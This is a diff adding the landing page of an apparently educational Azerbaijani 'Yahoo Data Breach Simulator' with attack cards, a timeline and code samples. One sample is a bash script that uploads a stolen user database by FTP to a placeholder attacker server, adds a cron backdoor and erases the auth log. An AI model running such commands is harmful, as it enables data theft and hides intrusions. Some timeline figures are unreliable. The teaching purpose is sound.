@@ -1,0 +1,448 @@
+<!DOCTYPE html>
+<html lang="az">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Yahoo Data Breach Simulator | Təhsil Platforması</title>
+  <meta name="description" content="2013-2014 Yahoo məlumat sızıntısının interaktiv təhsil simulyasiyası - Kibertəhlükəsizlik öyrənmə platforması">
+  
+  <!-- Fonts -->
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+  
+  <!-- Tailwind CSS -->
+  <link rel="stylesheet" href="css/styles.css">
+  
+  <!-- Socket.IO -->
+  <script src="https://cdn.socket.io/4.7.2/socket.io.min.js"></script>
+  
+  <style>
+    /* Inline critical styles for faster loading */
+    body {
+      font-family: 'Inter', system-ui, sans-serif;
+      background: linear-gradient(135deg, #0f0f1a 0%, #1a1a2e 50%, #16213e 100%);
+      min-height: 100vh;
+    }
+    .loading-screen {
+      position: fixed;
+      inset: 0;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: #0f0f1a;
+      z-index: 9999;
+      transition: opacity 0.5s ease;
+    }
+    .loading-screen.hidden {
+      opacity: 0;
+      pointer-events: none;
+    }
+  </style>
+</head>
+<body class="text-gray-200 overflow-x-hidden">
+  <!-- Loading Screen -->
+  <div id="loading-screen" class="loading-screen">
+    <div class="text-center">
+      <div class="w-16 h-16 border-4 border-yahoo-purple border-t-transparent rounded-full animate-spin mx-auto mb-4"></div>
+      <p class="text-gray-400">Sistem yüklənir...</p>
+    </div>
+  </div>
+
+  <!-- Matrix Background Effect -->
+  <canvas id="matrix-bg" class="fixed inset-0 pointer-events-none opacity-5 z-0"></canvas>
+
+  <!-- Warning Banner -->
+  <div class="fixed top-0 left-0 right-0 z-50 bg-gradient-to-r from-red-900/90 to-red-800/90 backdrop-blur-md border-b border-red-600/50">
+    <div class="container mx-auto px-4 py-3 flex items-center justify-center gap-3">
+      <span class="text-2xl">⚠️</span>
+      <p class="text-sm md:text-base font-medium text-red-100">
+        <span class="font-bold">TƏHSİL MƏQSƏDLİ:</span> Bu platform YALNIZ öyrənmə üçün nəzərdə tutulub. Real hücumlar qanunsuz və etik deyil!
+      </p>
+      <span class="text-2xl">⚠️</span>
+    </div>
+  </div>
+
+  <!-- Main Content -->
+  <main class="relative z-10 pt-20">
+    <!-- Hero Section -->
+    <section class="min-h-screen flex flex-col items-center justify-center px-4 py-16">
+      <div class="text-center max-w-4xl mx-auto animate-in">
+        <!-- Logo -->
+        <div class="mb-8 relative inline-block">
+          <div class="absolute inset-0 bg-yahoo-purple/30 blur-3xl rounded-full"></div>
+          <div class="relative bg-gradient-to-br from-yahoo-purple to-purple-600 p-6 rounded-2xl shadow-2xl shadow-purple-900/50">
+            <svg class="w-20 h-20 text-white mx-auto" viewBox="0 0 24 24" fill="currentColor">
+              <path d="M12.579.049c.282.146 1.206.602 2.086 1.032l.002.001a96.036 96.036 0 0 1 5.382 2.807c.267.158.545.321.777.462.207.126.378.238.465.302.01.015.018.024.018.024l.005.006a.51.51 0 0 1 .201.404v14.427a.525.525 0 0 1-.26.454L12.42 24.95a.509.509 0 0 1-.516 0L3.064 20.04a.524.524 0 0 1-.26-.454V5.17a.507.507 0 0 1 .203-.406l.008-.006s.013-.012.024-.024c.088-.064.258-.176.466-.302.232-.14.51-.304.776-.462a96.036 96.036 0 0 1 5.382-2.807l.002-.001c.88-.43 1.804-.886 2.086-1.032a.52.52 0 0 1 .328-.081.52.52 0 0 1 .328.049h-.003.003zm-.417 1.423L7.49 3.773l4.672 2.295 4.672-2.295c-1.55-.759-3.126-1.547-4.672-2.301zM4.3 5.492v13.148l6.862 3.809V9.301L4.3 5.492zm15.4 0l-6.862 3.809V22.45l6.862-3.809V5.492z"/>
+            </svg>
+          </div>
+        </div>
+
+        <!-- Title -->
+        <h1 class="text-4xl md:text-6xl lg:text-7xl font-bold mb-6">
+          <span class="bg-gradient-to-r from-white via-purple-200 to-purple-400 bg-clip-text text-transparent">
+            Yahoo
+          </span>
+          <br>
+          <span class="text-2xl md:text-3xl lg:text-4xl font-medium text-gray-400">
+            Data Breach Simulator
+          </span>
+        </h1>
+
+        <!-- Description -->
+        <p class="text-lg md:text-xl text-gray-400 mb-8 max-w-2xl mx-auto leading-relaxed">
+          2013-2014-cü illərdəki <span class="text-cyber-green font-semibold">3 milyard istifadəçi</span> məlumatının oğurlanmasını interaktiv şəkildə öyrənin. Kibertəhlükəsizlik mütəxəssisləri üçün professional təhsil platforması.
+        </p>
+
+        <!-- Stats -->
+        <div class="flex flex-wrap justify-center gap-6 mb-12">
+          <div class="glass-card px-6 py-4 text-center">
+            <div class="text-3xl md:text-4xl font-bold text-cyber-red" id="stat-users">3B+</div>
+            <div class="text-sm text-gray-500">İstifadəçi</div>
+          </div>
+          <div class="glass-card px-6 py-4 text-center">
+            <div class="text-3xl md:text-4xl font-bold text-cyber-blue" id="stat-data">2.8 TB</div>
+            <div class="text-sm text-gray-500">Məlumat</div>
+          </div>
+          <div class="glass-card px-6 py-4 text-center">
+            <div class="text-3xl md:text-4xl font-bold text-yellow-400" id="stat-time">48 saat</div>
+            <div class="text-sm text-gray-500">Hücum Müddəti</div>
+          </div>
+        </div>
+
+        <!-- CTA Button -->
+        <a href="#attacks" class="cyber-button inline-flex items-center gap-2 text-lg">
+          <span>Simulyasiyaya Başla</span>
+          <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M19 14l-7 7m0 0l-7-7m7 7V3"/>
+          </svg>
+        </a>
+      </div>
+
+      <!-- Scroll Indicator -->
+      <div class="absolute bottom-10 left-1/2 -translate-x-1/2 animate-bounce">
+        <svg class="w-8 h-8 text-gray-500" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+          <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M19 14l-7 7m0 0l-7-7m7 7V3"/>
+        </svg>
+      </div>
+    </section>
+
+    <!-- Attack Cards Section -->
+    <section id="attacks" class="py-20 px-4">
+      <div class="container mx-auto max-w-6xl">
+        <!-- Section Header -->
+        <div class="text-center mb-16 animate-in">
+          <h2 class="text-3xl md:text-4xl font-bold mb-4">
+            <span class="gradient-text">Hücum Simulyasiyaları</span>
+          </h2>
+          <p class="text-gray-400 max-w-2xl mx-auto">
+            Yahoo data breach-də istifadə edilmiş üç əsas hücum vektorunu real-time simulyasiya edin
+          </p>
+        </div>
+
+        <!-- Attack Grid -->
+        <div class="grid md:grid-cols-3 gap-8">
+          <!-- Cookie Attack Card -->
+          <div class="attack-card animate-in delay-100" onclick="navigateTo('cookie')">
+            <div class="attack-icon bg-gradient-to-br from-orange-500/20 to-yellow-500/20 border-orange-500/30">
+              <svg class="w-full h-full text-orange-400" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="1.5" d="M12 15v2m-6 4h12a2 2 0 002-2v-6a2 2 0 00-2-2H6a2 2 0 00-2 2v6a2 2 0 002 2zm10-10V7a4 4 0 00-8 0v4h8z"/>
+              </svg>
+            </div>
+            <h3 class="text-xl font-bold text-white mb-3 text-center group-hover:text-orange-400 transition-colors">
+              Forged Cookie Attack
+            </h3>
+            <p class="text-gray-400 text-sm mb-4 text-center">
+              MD5 zəifliyindən istifadə edərək saxta session cookie yaratmaq və admin girişi əldə etmək
+            </p>
+            <div class="flex flex-wrap gap-2 justify-center mb-4">
+              <span class="badge badge-warning">MD5 Bypass</span>
+              <span class="badge badge-danger">Session Hijack</span>
+            </div>
+            <div class="text-center">
+              <span class="text-orange-400 font-semibold inline-flex items-center gap-1 group-hover:gap-2 transition-all">
+                Simulyasiyaya Başla
+                <svg class="w-4 h-4" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                  <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 5l7 7-7 7"/>
+                </svg>
+              </span>
+            </div>
+          </div>
+
+          <!-- Phishing Attack Card -->
+          <div class="attack-card animate-in delay-200" onclick="navigateTo('phishing')">
+            <div class="attack-icon bg-gradient-to-br from-red-500/20 to-pink-500/20 border-red-500/30">
+              <svg class="w-full h-full text-red-400" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="1.5" d="M3 8l7.89 5.26a2 2 0 002.22 0L21 8M5 19h14a2 2 0 002-2V7a2 2 0 00-2-2H5a2 2 0 00-2 2v10a2 2 0 002 2z"/>
+              </svg>
+            </div>
+            <h3 class="text-xl font-bold text-white mb-3 text-center group-hover:text-red-400 transition-colors">
+              Spear-Phishing Attack
+            </h3>
+            <p class="text-gray-400 text-sm mb-4 text-center">
+              Hədəflənmiş phishing emailləri ilə admin credentials oğurlamaq və 2FA bypass etmək
+            </p>
+            <div class="flex flex-wrap gap-2 justify-center mb-4">
+              <span class="badge badge-danger">Social Engineering</span>
+              <span class="badge badge-warning">Credential Theft</span>
+            </div>
+            <div class="text-center">
+              <span class="text-red-400 font-semibold inline-flex items-center gap-1 group-hover:gap-2 transition-all">
+                Simulyasiyaya Başla
+                <svg class="w-4 h-4" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                  <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 5l7 7-7 7"/>
+                </svg>
+              </span>
+            </div>
+          </div>
+
+          <!-- Backdoor Attack Card -->
+          <div class="attack-card animate-in delay-300" onclick="navigateTo('backdoor')">
+            <div class="attack-icon bg-gradient-to-br from-green-500/20 to-emerald-500/20 border-green-500/30">
+              <svg class="w-full h-full text-green-400" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="1.5" d="M8 9l3 3-3 3m5 0h3M5 20h14a2 2 0 002-2V6a2 2 0 00-2-2H5a2 2 0 00-2 2v12a2 2 0 002 2z"/>
+              </svg>
+            </div>
+            <h3 class="text-xl font-bold text-white mb-3 text-center group-hover:text-green-400 transition-colors">
+              Backdoor Installation
+            </h3>
+            <p class="text-gray-400 text-sm mb-4 text-center">
+              FTP backdoor quraşdırıb 3 milyard istifadəçi məlumatını uzaq serverə ötürmək
+            </p>
+            <div class="flex flex-wrap gap-2 justify-center mb-4">
+              <span class="badge badge-success">Terminal Sim</span>
+              <span class="badge badge-info">Data Exfil</span>
+            </div>
+            <div class="text-center">
+              <span class="text-green-400 font-semibold inline-flex items-center gap-1 group-hover:gap-2 transition-all">
+                Simulyasiyaya Başla
+                <svg class="w-4 h-4" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                  <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 5l7 7-7 7"/>
+                </svg>
+              </span>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Timeline Section -->
+    <section class="py-20 px-4 bg-black/20">
+      <div class="container mx-auto max-w-4xl">
+        <div class="text-center mb-16">
+          <h2 class="text-3xl md:text-4xl font-bold mb-4">
+            <span class="gradient-text">Hücum Zaman Xətti</span>
+          </h2>
+          <p class="text-gray-400">Real Yahoo data breach hadisələrinin xronologiyası</p>
+        </div>
+
+        <div class="space-y-8">
+          <!-- Timeline Item 1 -->
+          <div class="flex gap-4 items-start animate-in">
+            <div class="flex-shrink-0 w-24 text-right">
+              <span class="text-cyber-blue font-mono font-bold">2013</span>
+            </div>
+            <div class="w-4 h-4 rounded-full bg-cyber-blue mt-1 flex-shrink-0 animate-pulse"></div>
+            <div class="glass-card p-4 flex-1">
+              <h4 class="font-bold text-white mb-1">İlk Hücum Başladı</h4>
+              <p class="text-gray-400 text-sm">Hakerlər Yahoo sistemlərinə ilk dəfə nüfuz etdi. 1 milyard istifadəçi məlumatı oğurlandı.</p>
+            </div>
+          </div>
+
+          <!-- Timeline Item 2 -->
+          <div class="flex gap-4 items-start animate-in delay-100">
+            <div class="flex-shrink-0 w-24 text-right">
+              <span class="text-yellow-400 font-mono font-bold">2014</span>
+            </div>
+            <div class="w-4 h-4 rounded-full bg-yellow-400 mt-1 flex-shrink-0 animate-pulse"></div>
+            <div class="glass-card p-4 flex-1">
+              <h4 class="font-bold text-white mb-1">İkinci Dalğa</h4>
+              <p class="text-gray-400 text-sm">Daha böyük hücum: 3 milyard hesab kompromit edildi. Bu, tarixdəki ən böyük data breach oldu.</p>
+            </div>
+          </div>
+
+          <!-- Timeline Item 3 -->
+          <div class="flex gap-4 items-start animate-in delay-200">
+            <div class="flex-shrink-0 w-24 text-right">
+              <span class="text-cyber-red font-mono font-bold">2016</span>
+            </div>
+            <div class="w-4 h-4 rounded-full bg-cyber-red mt-1 flex-shrink-0 animate-pulse"></div>
+            <div class="glass-card p-4 flex-1">
+              <h4 class="font-bold text-white mb-1">Hücum Aşkarlandı</h4>
+              <p class="text-gray-400 text-sm">Yahoo və FBI hücumu 2 il sonra aşkarladı. 4 haker (2-si rus FSB agenti) ittiham edildi.</p>
+            </div>
+          </div>
+
+          <!-- Timeline Item 4 -->
+          <div class="flex gap-4 items-start animate-in delay-300">
+            <div class="flex-shrink-0 w-24 text-right">
+              <span class="text-gray-400 font-mono font-bold">2017</span>
+            </div>
+            <div class="w-4 h-4 rounded-full bg-gray-400 mt-1 flex-shrink-0"></div>
+            <div class="glass-card p-4 flex-1">
+              <h4 class="font-bold text-white mb-1">Nəticələr</h4>
+              <p class="text-gray-400 text-sm">Yahoo-nun dəyəri 350 milyon dollar aşağı düşdü. Verizon Yahoo-nu diskontla aldı.</p>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Technical Info Section -->
+    <section class="py-20 px-4">
+      <div class="container mx-auto max-w-6xl">
+        <div class="text-center mb-16">
+          <h2 class="text-3xl md:text-4xl font-bold mb-4">
+            <span class="gradient-text">Texniki Detallar</span>
+          </h2>
+          <p class="text-gray-400">Hücumda istifadə edilmiş zəifliklər və metodlar</p>
+        </div>
+
+        <div class="grid md:grid-cols-2 gap-8">
+          <!-- Code Block 1 -->
+          <div class="terminal-window animate-in">
+            <div class="terminal-header">
+              <span class="terminal-dot bg-red-500"></span>
+              <span class="terminal-dot bg-yellow-500"></span>
+              <span class="terminal-dot bg-green-500"></span>
+              <span class="ml-4 text-gray-400 text-sm">Cookie Structure</span>
+            </div>
+            <div class="terminal-body">
+              <pre class="text-sm"><code class="text-cyber-green">// Yahoo Cookie Format (Vulnerable)
+Y=v=1&n=<span class="text-yellow-400">{USER_ID}</span>&l=<span class="text-cyan-400">{LOCALE}</span>&s=<span class="text-red-400">{MD5_SIG}</span>
+
+// Signature Generation (WEAK!)
+signature = <span class="text-red-400">MD5</span>(user_id + timestamp + SECRET_KEY)
+
+// Secret Key (LEAKED)
+SECRET_KEY = "<span class="text-red-400">yahoo_secret_2014</span>"
+
+// Forged Admin Cookie
+Y=v=1&n=<span class="text-green-400">1</span>&l=en-US&s=<span class="text-green-400">a7f3b2c1</span></code></pre>
+            </div>
+          </div>
+
+          <!-- Code Block 2 -->
+          <div class="terminal-window animate-in delay-100">
+            <div class="terminal-header">
+              <span class="terminal-dot bg-red-500"></span>
+              <span class="terminal-dot bg-yellow-500"></span>
+              <span class="terminal-dot bg-green-500"></span>
+              <span class="ml-4 text-gray-400 text-sm">Backdoor Script</span>
+            </div>
+            <div class="terminal-body">
+              <pre class="text-sm"><code class="text-cyber-green">#!/bin/bash
+# FTP Data Exfiltration
+
+<span class="text-gray-500"># Upload stolen database</span>
+ftp -n $ATTACKER_SERVER &lt;&lt;EOF
+user $FTP_USER $FTP_PASS
+binary
+put <span class="text-yellow-400">users_3billion.sql</span>
+bye
+EOF
+
+<span class="text-gray-500"># Add persistence</span>
+(crontab -l; echo "0 3 * * * /tmp/backdoor.sh") | crontab -
+
+<span class="text-gray-500"># Clean logs</span>
+echo "" > /var/log/auth.log</code></pre>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Footer -->
+    <footer class="py-12 px-4 border-t border-gray-800">
+      <div class="container mx-auto max-w-6xl">
+        <!-- Disclaimer -->
+        <div class="warning-banner mb-8">
+          <div class="flex items-start gap-3">
+            <span class="text-2xl">⚠️</span>
+            <div>
+              <h4 class="font-bold text-red-400 mb-2">Qanuni Xəbərdarlıq</h4>
+              <p class="text-gray-300 text-sm">
+                Bu platforma <strong>YALNIZ TƏHSİL MƏQSƏDLİDİR</strong>. Burada göstərilən texnikalardan real sistemlərə qarşı istifadə etmək 
+                <strong>QANUNSUZ</strong> və ağır cəza ilə nəticələnə bilər. Azərbaycan Cinayət Məcəlləsi, ABŞ CFAA və Avropa GDPR qanunları 
+                bu cür fəaliyyətləri ciddi şəkildə cəzalandırır.
+              </p>
+            </div>
+          </div>
+        </div>
+
+        <!-- Footer Links -->
+        <div class="flex flex-wrap justify-between items-center gap-4 text-sm text-gray-500">
+          <div>
+            © 2025 Yahoo Breach Simulator - Təhsil Layihəsi
+          </div>
+          <div class="flex gap-6">
+            <a href="#" class="hover:text-yahoo-purple transition-colors">Həqqinda</a>
+            <a href="#" class="hover:text-yahoo-purple transition-colors">Dokumentasiya</a>
+            <a href="#" class="hover:text-yahoo-purple transition-colors">GitHub</a>
+          </div>
+        </div>
+      </div>
+    </footer>
+  </main>
+
+  <!-- Scripts -->
+  <script src="js/app.js"></script>
+  <script>
+    // Page load handler
+    window.addEventListener('load', () => {
+      setTimeout(() => {
+        document.getElementById('loading-screen').classList.add('hidden');
+      }, 1000);
+    });
+
+    // Navigation function
+    function navigateTo(attack) {
+      const pages = {
+        'cookie': 'pages/cookie-attack.html',
+        'phishing': 'pages/phishing-attack.html',
+        'backdoor': 'pages/backdoor-attack.html'
+      };
+      window.location.href = pages[attack];
+    }
+
+    // Matrix background effect
+    const canvas = document.getElementById('matrix-bg');
+    if (canvas) {
+      const ctx = canvas.getContext('2d');
+      canvas.width = window.innerWidth;
+      canvas.height = window.innerHeight;
+
+      const chars = '01アイウエオカキクケコサシスセソタチツテト';
+      const fontSize = 14;
+      const columns = canvas.width / fontSize;
+      const drops = Array(Math.floor(columns)).fill(1);
+
+      function drawMatrix() {
+        ctx.fillStyle = 'rgba(15, 15, 26, 0.05)';
+        ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+        ctx.fillStyle = '#400090';
+        ctx.font = fontSize + 'px monospace';
+
+        for (let i = 0; i < drops.length; i++) {
+          const text = chars[Math.floor(Math.random() * chars.length)];
+          ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+
+          if (drops[i] * fontSize > canvas.height && Math.random() > 0.975) {
+            drops[i] = 0;
+          }
+          drops[i]++;
+        }
+      }
+
+      setInterval(drawMatrix, 50);
+
+      window.addEventListener('resize', () => {
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+      });
+    }
+  </script>
+</body>
+</html>
